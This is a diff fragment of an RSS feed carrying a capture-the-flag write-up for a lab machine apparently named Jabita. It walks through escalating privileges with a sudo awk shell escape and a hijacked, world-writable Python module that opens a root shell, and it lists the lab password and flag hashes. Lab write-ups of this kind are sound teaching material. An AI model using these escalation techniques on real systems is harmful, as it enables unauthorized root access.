+<p>The first thing I checked was sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p><img alt="sudo permissions" loading="lazy" src="/images/hmv/jabita/sudo_l_jack.png"></p>
+<p>The user <code>jack</code> could execute <code>awk</code> as <code>jaba</code> without supplying a password.</p>
+<p>Attempts to access <code>jaba</code>&rsquo;s home directory were unsuccessful because of permission restrictions.</p>
+<p><img alt="No permission" loading="lazy" src="/images/hmv/jabita/no_perm_home.png"></p>
+<p>Using GTFOBins and the awk documentation, I found that <code>awk</code> can execute arbitrary system commands.</p>
+<p>The following command spawned a shell as <code>jaba</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -u jaba /usr/bin/awk <span style="color:#e6db74">&#39;BEGIN {system(&#34;/bin/sh&#34;)}&#39;</span>
+</span></span></code></pre></div><p><img alt="AWK exploit" loading="lazy" src="/images/hmv/jabita/exp_awk_sudo_jaba.png"></p>
+<hr>
+<h3 id="jaba--root">jaba → root</h3>
+<p>After switching to <code>jaba</code>, I found the user flag and a Python history file.</p>
+<p>Reading <code>.python_history</code> revealed:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>chmod u+s /bin/bash
+</span></span></code></pre></div><p><img alt="Python history" loading="lazy" src="/images/hmv/jabita/flag_py_hist.png"></p>
+<p>This suggested that a SUID binary might have been created.</p>
+<p>I searched for SUID files:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -perm -4000 -type f 2&gt;/dev/null
+</span></span></code></pre></div><p>However, no unusual SUID binaries were found.</p>
+<p><img alt="No SUID" loading="lazy" src="/images/hmv/jabita/find_no_suid.png"></p>
+<p>Running <code>sudo -l</code> again revealed a more interesting entry.</p>
+<p><img alt="sudo -l jaba" loading="lazy" src="/images/hmv/jabita/sudo_l_jaba.png"></p>
+<p>The user could execute:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/usr/bin/python3 /usr/bin/clean.py
+</span></span></code></pre></div><p>as root.</p>
+<hr>
+<h4 id="python-library-hijacking">Python Library Hijacking</h4>
+<p>Inspecting <code>clean.py</code> showed that it imported a custom module:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">import</span> wild
+</span></span></code></pre></div><p>I searched for the module location:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -type f -name wild.py -ls 2&gt;/dev/null
+</span></span></code></pre></div><p>The discovered <code>wild.py</code> file was writable by all users.</p>
+<p>I replaced its contents with:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">import</span> os
+</span></span><span style="display:flex;"><span>os<span style="color:#f92672">.</span>system(<span style="color:#e6db74">&#34;bash -i&#34;</span>)
+</span></span></code></pre></div><p>Running the allowed sudo command executed the modified module as root.</p>
+<p><img alt="Root shell" loading="lazy" src="/images/hmv/jabita/su_root.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>jack:joaninha
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:2e0942f09699435811c1be613cbc7a39
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:f4bb4cce1d4ed06fc77ad84ccf70d3fe
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
